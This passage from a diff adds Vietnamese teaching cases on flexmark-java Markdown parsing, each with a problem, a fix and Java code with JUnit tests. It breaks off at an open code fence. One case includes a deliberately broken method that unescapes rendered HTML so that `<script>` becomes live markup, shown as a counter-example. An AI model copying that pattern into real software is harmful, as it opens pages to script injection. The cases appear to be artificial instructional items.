+        knowledge: "Trong CommonMark, nội dung bên trong `Code` (inline code span) và `FencedCodeBlock`/`IndentedCodeBlock` được coi là văn bản nguyên nghĩa (literal text), không phân tích inline markup hay thẻ HTML bên trong; khi xuất HTML, `HtmlRenderer` tự động escape `<`, `>`, `&` thành `&lt;`, `&gt;`, `&amp;`. Nếu đầu ra bị diễn giải thành markup, nguyên nhân thường do cú pháp fence đóng/mở sai khiến parser coi là `HtmlBlock`, hoặc pipeline tự chỉnh sửa/unescape chuỗi HTML sau khi render."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Có hai lỗi thường gặp khiến khối code bị trình duyệt hiểu thành thẻ HTML thật:
+            1. **Hậu xử lý gọi `HtmlUtils.htmlUnescape(...)` trên chuỗi HTML đã render**, làm hỏng cơ chế escape tự động (`&lt;div&gt;` bị giải ngược thành `<div>` thật!).
+            2. **Cú pháp code fence sai quy cách** (ví dụ thiếu xuống dòng sau dấu mở ```` ``` ```` hoặc đặt thẻ `<pre><code>` thô thay vì fence CommonMark) khiến flexmark phân tích nhầm thành `HtmlBlock` hoặc `Paragraph`.
+          - **Phản ví dụ lỗi:** Ví dụ tài liệu viết ```` ```xml\n<bean id="a" value="x & y"/>\n``` ```` nhưng sau bước hậu xử lý unescape thừa, trình duyệt nhận `<bean ...>` thành thẻ HTML vô hình và làm mất hẳn ví dụ XML trên giao diện.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Kiểm chứng `HtmlRenderer` chuẩn vs Lỗi Unescape thừa)
+
+          ```java
+          // src/main/java/com/example/docs/CodeBlockLiteralRenderer.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+
+          public class CodeBlockLiteralRenderer {
+
+              private final Parser parser = Parser.builder().build();
+              private final HtmlRenderer renderer = HtmlRenderer.builder().build();
+
+              // BEFORE (Loi): Hau xu ly unescape lam mat escape trong <pre><code>
+              public String renderBrokenWithPostUnescape(String markdown) {
+                  String html = renderer.render(parser.parse(markdown));
+                  return html.replace("&lt;", "<").replace("&gt;", ">").replace("&amp;", "&");
+              }
+
+              // AFTER: De flexmark tu escape dung chuan CommonMark ben trong FencedCodeBlock va Code span
+              public String renderSafely(String markdown) {
+                  Node document = parser.parse(markdown);
+                  return renderer.render(document);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/CodeBlockLiteralRendererTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class CodeBlockLiteralRendererTest {
+
+              private final CodeBlockLiteralRenderer renderer = new CodeBlockLiteralRenderer();
+
+              @Test
+              void shouldEscapeAngleBracketsAndAmpersandInsideCodeSpanAndFence() {
+                  String md = "Dùng thẻ `<script>` và toán tử `a && b`:\n\n"
+                            + "```xml\n"
+                            + "<dependency name=\"a&b\"/>\n"
+                            + "```\n";
+
+                  // Before: unescape lam lo the <script> va <dependency> thanh HTML that!
+                  String broken = renderer.renderBrokenWithPostUnescape(md);
+                  assertTrue(broken.contains("<code><script></code>"));
+
+                  // After: giu nguyen dang escaped ben trong <code> va <pre><code>
+                  String safe = renderer.renderSafely(md);
+                  assertTrue(safe.contains("<code>&lt;script&gt;</code>"));
+                  assertTrue(safe.contains("<code>a &amp;&amp; b</code>"));
+                  assertTrue(safe.contains("&lt;dependency name=&quot;a&amp;b&quot;/&gt;")
+                          || safe.contains("&lt;dependency name=\"a&amp;b\"/&gt;"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=CodeBlockLiteralRendererTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử code fence bên trong có chứa chuỗi `~~~` hoặc 3 dấu backtick: mở và đóng fence ngoài bằng 4 dấu backtick hoặc `~~~`, nếu dùng 3 backtick thì parser sẽ đóng sớm khối code và biến phần sau thành văn bản/HTML thô.
+            2. Thử inline code span có chứa backtick bên trong bằng cú pháp double backtick: `` `x < y` ``.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một dịch vụ Java quét Markdown để trích tất cả liên kết đến tài liệu nội bộ bằng cách đọc mọi Text node; các liên kết dạng reference ở cuối tệp không được nhận diện và một số chuỗi URL trong code block lại bị tính nhầm. Nhóm cần đánh giá cách duyệt cây AST và phân biệt node liên kết với văn bản hiển thị."
+        resolve: "Thay đổi visitor từ duyệt `Text.class` sang xử lý các node liên kết chuyên biệt: `Link.class`, `LinkRef.class`, `AutoLink.class` (và `Image.class` / `ImageRef.class` nếu cần). Với `LinkRef`, gọi `node.getReferenceNode(document)` (hoặc tra cứu `ReferenceRepository` qua `Parser.REFERENCES.get(document)`) để lấy `Reference` thực tế chứa URL đích, thay vì đọc text con bên trong node vốn chỉ là nhãn hiển thị; cách này đồng thời bỏ qua các URL nằm trong `FencedCodeBlock` hoặc `Code`."
+        knowledge: "Trong AST của flexmark-java, nội dung văn bản hiển thị nằm ở node `Text` con, còn URL đích thực sự là thuộc tính của node `Link`/`AutoLink` hoặc được phân giải từ `ReferenceRepository` đối với `LinkRef` (`[nhãn][ref]`). Ngược lại, văn bản bên trong khối code nằm trong node `FencedCodeBlock`/`Code` chứ không phải node liên kết, nên duyệt đúng kiểu node AST sẽ loại bỏ cả lỗi bỏ sót reference lẫn nhận diện nhầm URL mẫu."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Visitor cũ duyệt mọi `Text.class` rồi dùng regex dò URL. Cách này hỏng ở 3 điểm:
+            1. Trong `[Xem hướng dẫn](https://docs.internal/guide)`, node `Text` con chỉ chứa nhãn `"Xem hướng dẫn"`, còn URL nằm trên thuộc tính `Link.getUrl()`.
+            2. Với `[Hướng dẫn][ref1]` (`LinkRef`), URL không nằm trên `LinkRef` mà nằm trong `Reference` ở cuối file (tra qua `ReferenceRepository`).
+            3. Chuỗi `https://example.com` nằm trong `FencedCodeBlock` / `Code` bị bắt nhầm thành liên kết thật.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`AstLinkExtractor` + JUnit 5 Test cho `Link`, `LinkRef`, `AutoLink`)
+
+          ```java
+          // src/main/java/com/example/docs/AstLinkExtractor.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.AutoLink;
+          import com.vladsch.flexmark.ast.Link;
+          import com.vladsch.flexmark.ast.LinkRef;
+          import com.vladsch.flexmark.ast.Reference;
+          import com.vladsch.flexmark.ast.util.ReferenceRepository;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+
+          import java.util.ArrayList;
+          import java.util.List;
+
+          public class AstLinkExtractor {
+
+              private final Parser parser = Parser.builder().build();
+
+              public List<String> extractAllUrls(String markdown) {
+                  Document document = parser.parse(markdown);
+                  ReferenceRepository refs = Parser.REFERENCES.get(document);
+                  List<String> urls = new ArrayList<>();
+
+                  NodeVisitor visitor = new NodeVisitor(
+                      new VisitHandler<>(Link.class, link -> urls.add(link.getUrl().toString())),
+                      new VisitHandler<>(AutoLink.class, autoLink -> urls.add(autoLink.getUrl().toString())),
+                      new VisitHandler<>(LinkRef.class, linkRef -> {
+                          Reference ref = linkRef.getReferenceNode(refs);
+                          if (ref != null) {
+                              urls.add(ref.getUrl().toString());
+                          }
+                      })
+                  );
+                  visitor.visit(document);
+                  return List.copyOf(urls);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/AstLinkExtractorTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class AstLinkExtractorTest {
+
+              @Test
+              void shouldExtractInlineAndReferenceLinksWhileIgnoringUrlsInCode() {
+                  String md = "Xem [tài liệu nội bộ](https://docs.internal/setup) và [quy chuẩn][std].\n"
+                            + "Hoặc vào <https://docs.internal/faq>.\n\n"
+                            + "```bash\n"
+                            + "curl https://sample-only-not-a-link.internal/ping\n"
+                            + "```\n\n"
+                            + "[std]: https://docs.internal/standards\n";
+
+                  List<String> urls = new AstLinkExtractor().extractAllUrls(md);
+                  assertEquals(List.of(
+                      "https://docs.internal/setup",
+                      "https://docs.internal/standards",
+                      "https://docs.internal/faq"
+                  ), urls);
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=AstLinkExtractorTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm `AutolinkExtension.create()` nếu văn bản có bare URL không bọc `<...>`: bổ sung `VisitHandler<>(AutoLink.class, ...)` hoặc `MailLink.class` để thu thập chính xác.
+            2. Thử liên kết dạng collapsed/shortcut reference (`[std][]` hoặc `[std]`): xác nhận `linkRef.getReferenceNode(refs)` vẫn phân giải đúng tới `[std]: https://...`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một nền tảng học tập muốn đổi toàn bộ liên kết ảnh tương đối sang địa chỉ CDN; script hiện thay chuỗi '![](' bằng regex, làm hỏng đường dẫn có dấu ngoặc và các ví dụ Markdown nằm trong code fence. Người học cần phân tích cách biến đổi node ảnh hoặc liên kết trong AST và giữ nguyên nội dung không thuộc phạm vi chỉnh sửa."
+        resolve: "Dùng `Parser` dựng AST rồi chạy `NodeVisitor` chỉ xử lý `Image.class` (và `Reference.class` nếu có `ImageRef`), kiểm tra `url` là đường dẫn tương đối rồi cập nhật `image.setUrl(...)` (hoặc cấu hình `LinkResolver` nếu chỉ cần đổi lúc render HTML), sau đó dùng `Formatter.builder(options).build().render(document)` để xuất lại Markdown nếu cần lưu tài liệu đã chuyển đổi. Nhờ biến đổi trên AST, các ví dụ nằm trong code fence và các đường dẫn chứa dấu ngoặc hợp lệ được giữ nguyên vẹn."
+        knowledge: "Regex trên chuỗi thô không nhận biết được ngữ cảnh đóng/mở dấu ngoặc lồng nhau theo quy tắc CommonMark cũng như không phân biệt được cú pháp ảnh thật với ví dụ trong code block. Sửa trực tiếp thuộc tính URL trên node `Image`/`Reference` trong AST rồi kết xuất qua `Formatter` hoặc `LinkResolver` của `HtmlRenderer` bảo toàn toàn bộ cấu trúc cú pháp còn lại."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Biểu thức chính quy `replaceAll("!\\[([^\\]]*)\\]\\(([^)]+)\\)", ...)` cắt cụt đường dẫn ngay tại dấu `)` đầu tiên (làm hỏng `images/arch(v2).png`) và sửa luôn cả đoạn hướng dẫn cú pháp `![]()` nằm trong code fence.
+          - **Phản ví dụ lỗi:** Input `![Sơ đồ](assets/arch(v2).png)` bị regex sửa sai thành `![Sơ đồ](https://cdn.example/assets/arch(v2).png` (mất ngoặc đóng hoặc dư ngoặc), còn ví dụ trong ```` ```markdown\n![demo](a.png)\n``` ```` cũng bị biến thành URL CDN ngoài ý muốn.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`MarkdownCdnImageRewriter` AST + Formatter + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/MarkdownCdnImageRewriter.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.Image;
+          import com.vladsch.flexmark.ast.ImageRef;
+          import com.vladsch.flexmark.ast.Reference;
+          import com.vladsch.flexmark.ast.util.ReferenceRepository;
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import com.vladsch.flexmark.util.sequence.BasedSequence;
+
+          public class MarkdownCdnImageRewriter {
+
+              private final Parser parser = Parser.builder().build();
+              private final Formatter formatter = Formatter.builder().build();
+
+              public String rewriteRelativeImagesToCdn(String markdown, String cdnBaseUrl) {
+                  Document document = parser.parse(markdown);
+                  ReferenceRepository refs = Parser.REFERENCES.get(document);
+                  String normalizedBase = cdnBaseUrl.endsWith("/") ? cdnBaseUrl.substring(0, cdnBaseUrl.length() - 1) : cdnBaseUrl;
+
+                  NodeVisitor visitor = new NodeVisitor(
+                      new VisitHandler<>(Image.class, image -> {
+                          String url = image.getUrl().toString();
+                          if (isRelativePath(url)) {
+                              image.setUrl(BasedSequence.of(toCdn(normalizedBase, url)));
+                          }
+                      }),
+                      new VisitHandler<>(ImageRef.class, imageRef -> {
+                          Reference ref = imageRef.getReferenceNode(refs);
+                          if (ref != null && isRelativePath(ref.getUrl().toString())) {
+                              ref.setUrl(BasedSequence.of(toCdn(normalizedBase, ref.getUrl().toString())));
+                          }
+                      })
+                  );
+                  visitor.visit(document);
+                  return formatter.render(document);
+              }
+
+              private boolean isRelativePath(String url) {
+                  return url != null && !url.isBlank()
+                      && !url.startsWith("http://") && !url.startsWith("https://") && !url.startsWith("data:");
+              }
+
+              private String toCdn(String base, String relative) {
+                  String clean = relative.startsWith("./") ? relative.substring(2) : relative;
+                  clean = clean.startsWith("/") ? clean.substring(1) : clean;
+                  return base + "/" + clean;
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MarkdownCdnImageRewriterTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MarkdownCdnImageRewriterTest {
+
+              @Test
+              void shouldRewriteParenthesizedRelativeImagesWithoutTouchingCodeFences() {
+                  String md = "![Sơ đồ](assets/arch(v2).png)\n\n"
+                            + "```markdown\n"
+                            + "![Ví dụ không đổi](assets/sample.png)\n"
+                            + "```\n";
+
+                  String updated = new MarkdownCdnImageRewriter()
+                      .rewriteRelativeImagesToCdn(md, "https://cdn.example.com");
+
+                  assertTrue(updated.contains("![Sơ đồ](https://cdn.example.com/assets/arch(v2).png)"));
+                  assertTrue(updated.contains("![Ví dụ không đổi](assets/sample.png)"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=MarkdownCdnImageRewriterTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử ảnh tham chiếu `![Ảnh][ref-1]` với `[ref-1]: ./img/logo.png`: xác nhận `Reference` ở cuối file được cập nhật sang CDN mà không tạo bản sao dư thừa.
+            2. Nếu bạn không muốn sửa lưu trữ nguồn Markdown mà chỉ muốn đổi URL lúc hiển thị web, ưu tiên chuyển sang `LinkResolver` trong `HtmlRenderer` (tương tự cơ chế phân giải ngữ cảnh trang).
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: "Điều hướng heading, chuẩn hóa Formatter và tương đương ngữ nghĩa"
+    cases:
+      - index: 0
+        situation: "Một tài liệu hướng dẫn có nhiều heading tiếng Việt trùng tên 'Cấu hình'; chức năng tạo anchor tự động gán cùng ID cho các heading khiến liên kết từ mục lục luôn dẫn tới mục đầu tiên. Đội phát triển cần xác định quy tắc sinh định danh và tính duy nhất khi biến AST thành trang HTML điều hướng."
+        resolve: "Cấu hình `HtmlRenderer.GENERATE_HEADER_ID` bật `true` và sử dụng `HeaderIdGeneratorFactory` chuẩn của flexmark (mặc định `HeaderIdGenerator` hỗ trợ khử trùng bằng hậu tố `-1`, `-2`, ... khi xuất hiện trùng lặp trong cùng tài liệu), đồng thời bảo đảm bộ quy tắc chuẩn hóa ký tự Unicode tiếng Việt sang slug nhất quán giữa phần sinh ID heading và phần sinh liên kết mục lục (như `TocExtension`). Viết test kiểm chứng với nhiều heading tiếng Việt trùng tên có dấu để xác nhận mọi thuộc tính `id` trong HTML là duy nhất và khớp `href` mục lục."
+        knowledge: "Trong HTML, thuộc tính `id` phải là duy nhất trên toàn bộ DOM; nếu chức năng sinh anchor tự viết chỉ băm/chuẩn hóa văn bản từng heading độc lập mà không theo dõi trạng thái đã cấp phát trên toàn tài liệu, các heading trùng tên sẽ nhận cùng `id`. Bộ `HtmlIdGenerator` của flexmark duyệt theo ngữ cảnh tài liệu để thêm hậu tố phân biệt tuần tự và đồng bộ với `TocExtension`."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Bộ sinh anchor tự viết xử lý từng heading độc lập (`slugify(heading.getText())`) mà không lưu tập ID đã cấp phát theo tài liệu, hoặc dùng biểu thức bỏ dấu chỉ giữ `[a-z0-9]` nhưng thiếu cơ chế thêm hậu tố khử trùng (`-1`, `-2`).
+          - **Phản ví dụ lỗi:** Tài liệu có 3 mục `## Cấu hình` (cho Database, Redis, Kafka). Cả ba thẻ `<h2>` đều nhận `id="c-u-h-nh"` hoặc `id="cau-hinh"`, dẫn tới khi bấm mục lục *"Cấu hình (Kafka)"*, trình duyệt cuộn nhầm về mục *"Cấu hình (Database)"* đầu tiên.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`VietnameseHeaderIdConfig` + `TocExtension` + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/NavigationMarkdownService.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.toc.TocExtension;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.html.renderer.HeaderIdGenerator;
+          import com.vladsch.flexmark.html.renderer.HeaderIdGeneratorFactory;
+          import com.vladsch.flexmark.html.renderer.HtmlIdGenerator;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+
+          import java.text.Normalizer;
+          import java.util.HashMap;
+          import java.util.List;
+          import java.util.Locale;
+          import java.util.Map;
+
+          public class NavigationMarkdownService {
+
+              private final Parser parser;
+              private final HtmlRenderer renderer;
+
+              public NavigationMarkdownService() {
+                  MutableDataSet options = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(TocExtension.create()))
+                      .set(HtmlRenderer.GENERATE_HEADER_ID, true)
+                      .set(HtmlRenderer.HEADER_ID_GENERATOR_NO_DUPED_DASHES, true);
+
+                  this.parser = Parser.builder(options).build();
+                  this.renderer = HtmlRenderer.builder(options)
+                      .headerIdGeneratorFactory(new VietnameseUniqueHeaderIdGeneratorFactory())
+                      .build();
+              }
+
+              public String renderWithToc(String markdown) {
+                  Document doc = parser.parse(markdown);
+                  return renderer.render(doc);
+              }
+
+              // Bo sinh ID dong bo ca TocExtension lan Heading trong cung tai lieu
+              static class VietnameseUniqueHeaderIdGeneratorFactory implements HeaderIdGeneratorFactory {
+                  @Override
+                  public HtmlIdGenerator create() {
+                      return new HeaderIdGenerator() {
+                          private final Map<String, Integer> seenCounts = new HashMap<>();
+
+                          @Override
+                          public String getId(Node node) {
+                              String base = toVietnameseSlug(node.getChars().toString());
+                              // Tuong thich khi node la Heading -> lay van ban heading sach
+                              if (node instanceof com.vladsch.flexmark.ast.Heading h) {
+                                  base = toVietnameseSlug(h.getText().toString());
+                              }
+                              int count = seenCounts.merge(base, 1, Integer::sum);
+                              return count == 1 ? base : base + "-" + (count - 1);
+                          }
+                      };
+                  }
+
+                  static String toVietnameseSlug(String text) {
+                      String replaced = text.replace('đ', 'd').replace('Đ', 'D');
+                      String decomposed = Normalizer.normalize(replaced, Normalizer.Form.NFD)
+                          .replaceAll("\\p{InCombiningDiacriticalMarks}+", "");
+                      String slug = decomposed.toLowerCase(Locale.ROOT)
+                          .replaceAll("[^a-z0-9]+", "-")
+                          .replaceAll("^-+|-+$", "");
+                      return slug.isEmpty() ? "section" : slug;
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/NavigationMarkdownServiceTest.java
+          package com.example.docs;
+
+          import org.jsoup.Jsoup;
+          import org.jsoup.nodes.Document;
+          import org.jsoup.select.Elements;
+          import org.junit.jupiter.api.Test;
+
+          import java.util.HashSet;
+          import java.util.Set;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class NavigationMarkdownServiceTest {
+
+              @Test
+              void shouldGenerateUniqueVietnameseHeaderIdsMatchingTocLinks() {
+                  String md = "[TOC]\n\n"
+                            + "## Cấu hình\nNoi dung 1\n\n"
+                            + "## Cấu hình\nNoi dung 2\n\n"
+                            + "## Cấu hình\nNoi dung 3\n";
+
+                  String html = new NavigationMarkdownService().renderWithToc(md);
+                  Document dom = Jsoup.parseBodyFragment(html);
+                  Elements headings = dom.select("h2[id]");
+                  assertEquals(3, headings.size());
+
+                  Set<String> ids = new HashSet<>();
+                  headings.forEach(h -> ids.add(h.attr("id")));
+                  assertEquals(Set.of("cau-hinh", "cau-hinh-1", "cau-hinh-2"), ids);
+
+                  // Xac nhan muc luc tro dung toi 3 anchor khac nhau
+                  assertTrue(html.contains("href=\"#cau-hinh\""));
+                  assertTrue(html.contains("href=\"#cau-hinh-1\""));
+                  assertTrue(html.contains("href=\"#cau-hinh-2\""));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=NavigationMarkdownServiceTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử tạo một heading chỉ toàn ký tự đặc biệt hoặc emoji (`## 🚀`) và một heading `"Cấu hình 1"` đứng trước hai heading `"Cấu hình"`: kiểm tra xem `seenCounts` có bị đụng `"cau-hinh-1"` với heading thứ hai trùng tên `"Cấu hình"` hay không (nếu `"cau-hinh-1"` đã có rồi thì tiếp tục tăng hậu tố cho tới khi chưa tồn tại trong `seenCounts`).
+            2. Dùng `HtmlRenderer.HEADER_ID_GENERATOR_RESOLVE_DUPES` trên `HeaderIdGenerator` mặc định của flexmark nếu không cần chuẩn hóa bỏ dấu tiếng Việt tùy chỉnh.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một công cụ chuẩn hóa Markdown bằng Formatter tự động căn lề danh sách lồng nhau, nhưng bản xuất thay đổi mức thụt lề của các đoạn code trong danh sách, khiến lệnh shell được trình bày thành đoạn văn thường. Nhóm cần đánh giá tiêu chí tương đương ngữ nghĩa giữa đầu vào và đầu ra sau khi format."
+        resolve: "Kiểm tra cấu hình `Formatter` (`LIST_CONTENT_INDENT`, `LISTS_ITEM_CONTENT_INDENT`, các tùy chọn thụt lề) và viết bài kiểm thử tương đương ngữ nghĩa (round-trip test): parse Markdown gốc thành AST1 -> format thành Markdown mới -> parse lại thành AST2 -> render cả hai ra HTML (hoặc so sánh cây AST chuẩn hóa) để phát hiện mọi trường hợp khối `IndentedCodeBlock` hoặc `FencedCodeBlock` bên trong `ListItem` bị tụt lề thành `Paragraph`. Ưu tiên dùng `FencedCodeBlock` trong danh sách lồng nhau vì ít nhạy cảm với thay đổi độ rộng marker danh sách."
+        knowledge: "Trong CommonMark, số khoảng trắng cần để thụt lề một đoạn nội dung hoặc khối code lồng trong `ListItem` phụ thuộc trực tiếp vào độ rộng marker của mục danh sách (`- `, `1. `, `10. `). Do đó, tiêu chí kiểm định Formatter đúng đắn không phải là so khớp bề mặt chuỗi ký tự mà là tính bất biến ngữ nghĩa: tài liệu sau format khi parse lại phải tạo ra cấu trúc AST và HTML tương đương với tài liệu gốc."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Trong CommonMark, một `IndentedCodeBlock` nằm bên trong `ListItem` (ví dụ sau `1. `) phải thụt lề ít nhất `2 + 4 = 6` khoảng trắng (hoặc `3 + 4 = 7` sau `10. `). Nếu bộ format tự viết hoặc cấu hình sai `Formatter` ép lại số khoảng trắng căn lề cố định mà không giữ đúng độ rộng marker + 4 spaces, khối lệnh shell bị tụt về đoạn văn `Paragraph` bình thường.
+          - **Phản ví dụ lỗi:** Input:
+            ```markdown
+            1. Chạy kiểm tra:
+
+                  mvn clean test
+            ```
+            Nếu bị format tụt lề còn 2 khoảng trắng (`  mvn clean test`), lần parse kế tiếp sẽ coi đó là văn bản tiếp nối của mục danh sách thay vì thẻ `<pre><code>`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Semantic Equivalence Round-Trip Verifier + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/MarkdownSemanticFormatter.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.jsoup.Jsoup;
+
+          public class MarkdownSemanticFormatter {
+
+              private final Parser parser;
+              private final Formatter formatter;
+              private final HtmlRenderer renderer;
+
+              public MarkdownSemanticFormatter() {
+                  MutableDataSet options = new MutableDataSet()
+                      .set(Formatter.LISTS_ITEM_CONTENT_INDENT, true);
+                  this.parser = Parser.builder(options).build();
+                  this.formatter = Formatter.builder(options).build();
+                  this.renderer = HtmlRenderer.builder(options).build();
+              }
+
+              public String formatAndVerifySemanticEquivalence(String originalMarkdown) {
+                  Node originalAst = parser.parse(originalMarkdown);
+                  String originalHtml = normalizeHtml(renderer.render(originalAst));
+
+                  String formattedMarkdown = formatter.render(originalAst);
+                  Node reparsedAst = parser.parse(formattedMarkdown);
+                  String reparsedHtml = normalizeHtml(renderer.render(reparsedAst));
+
+                  if (!originalHtml.equals(reparsedHtml)) {
+                      throw new IllegalStateException("Formatter lam thay doi ngu nghia HTML!\nBefore:\n"
+                          + originalHtml + "\nAfter:\n" + reparsedHtml);
+                  }
+                  return formattedMarkdown;
+              }
+
+              private String normalizeHtml(String html) {
+                  var doc = Jsoup.parseBodyFragment(html);
+                  doc.outputSettings().prettyPrint(false);
+                  return doc.body().html().trim();
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MarkdownSemanticFormatterTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MarkdownSemanticFormatterTest {
+
+              @Test
+              void shouldPreserveNestedCodeBlockInsideOrderedListAfterFormatting() {
+                  String md = "1. Khởi chạy ứng dụng:\n\n"
+                            + "   ```bash\n"
+                            + "   java -jar app.jar\n"
+                            + "   ```\n\n"
+                            + "2. Bước tiếp theo\n";
+
+                  MarkdownSemanticFormatter svc = new MarkdownSemanticFormatter();
+                  String formatted = svc.formatAndVerifySemanticEquivalence(md);
+                  assertTrue(formatted.contains("```bash"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử round-trip JUnit 5:**
+            ```bash
+            mvn test -Dtest=MarkdownSemanticFormatterTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm mục danh sách có số thứ tự 2 chữ số (`10. Mục thứ mười` chứa cả `IndentedCodeBlock` 7 spaces lẫn `FencedCodeBlock`) và chạy `formatAndVerifySemanticEquivalence(...)` để kiểm chứng tính bất biến ngữ nghĩa.
+            2. Đề xuất quy chuẩn tác giả dùng `FencedCodeBlock` (3 backtick) thay cho `IndentedCodeBlock` bên trong danh sách lồng nhau để tránh nhạy cảm với độ rộng marker danh sách.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một hệ thống tài liệu có file Markdown sử dụng dòng trống để tách đoạn và hai khoảng trắng cuối dòng để xuống hàng; bước chuẩn hóa xóa toàn bộ khoảng trắng cuối dòng nên lời thơ và địa chỉ trong tài liệu bị gộp thành một dòng. Người học cần phân tích sự khác nhau giữa soft line break và hard line break trong CommonMark."
+        resolve: "Loại bỏ bước tiền xử lý cắt trắng cuối dòng (trim trailing whitespace) chạy trước parser, hoặc cấu hình `Formatter` giữ nguyên `HardLineBreak` (hoặc chuẩn hóa hard break bằng dấu gạch chéo ngược `\\` cuối dòng thay vì hai dấu cách để tránh bị editor/linter xóa nhầm). Nếu hệ thống cần giữ mọi ngắt dòng đơn thành `<br>`, kiểm tra xem có cố ý cấu hình `HtmlRenderer.SOFT_BREAK` thành `<br />` hay vẫn tuân thủ CommonMark chuẩn."
+        knowledge: "Theo CommonMark, một ký tự xuống dòng đơn trong đoạn văn là `SoftLineBreak` (thường hiển thị thành khoảng trắng nối tiếp trên cùng dòng trong HTML), còn hai hoặc nhiều dấu cách cuối dòng (hoặc dấu `\\` trước xuống dòng) là `HardLineBreak` (kết xuất thành `<br />`). Việc xóa toàn bộ khoảng trắng cuối dòng bằng script văn bản thuần đã vô tình phá hủy các `HardLineBreak` có ý nghĩa trong tài liệu."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Một hook linter/pre-commit chạy `line.replaceAll("\\s+$", "")` lên file `.md` trước khi parse. Trong CommonMark, ngắt dòng đơn là `SoftLineBreak` (nối dòng trên HTML), chỉ có **2+ khoảng trắng cuối dòng** hoặc **dấu `\` trước xuống dòng** mới là `HardLineBreak` (`<br />`).
+          - **Phản ví dụ lỗi:** Địa chỉ:
+            ```markdown
+            Tầng 5, Tòa nhà A  
+            Số 12 Phố Huế  
+            Hà Nội
+            ```
+            Sau khi script xóa khoảng trắng cuối dòng, cả 3 dòng bị gộp thành một dòng duy nhất: `Tầng 5, Tòa nhà A Số 12 Phố Huế Hà Nội` (mất sạch thẻ `<br />`).
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Bảo toàn `HardLineBreak` + Chuyển sang Backslash `\` an toàn)
+
+          ```java
